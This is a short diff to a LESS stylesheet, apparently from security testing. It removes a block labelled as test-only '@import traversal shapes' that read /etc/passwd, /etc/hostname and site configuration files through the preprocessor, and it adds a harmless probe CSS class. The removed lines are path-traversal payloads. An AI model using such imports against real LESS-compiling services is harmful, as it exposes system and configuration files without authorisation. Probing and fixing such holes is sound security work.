@@ -1,9 +1,3 @@
-/* RCE11 T3: local @import traversal shapes (testing only) */
-@import "../../../../../../../../etc/passwd";
-@import "/etc/passwd";
-@import (inline) "../../../../../../../../etc/hostname";
-@import "../../site.region";
-@import "../template.conf";
 
 /* CSS pre-processing by {less}. http://lesscss.org/
 ***************************************************/
@@ -121,3 +115,6 @@ body.collection-type-blog.view-list {
 }
 
 
+
+/* r11:ctl-plain */
+.r11-probe-ok { color: #123457; }
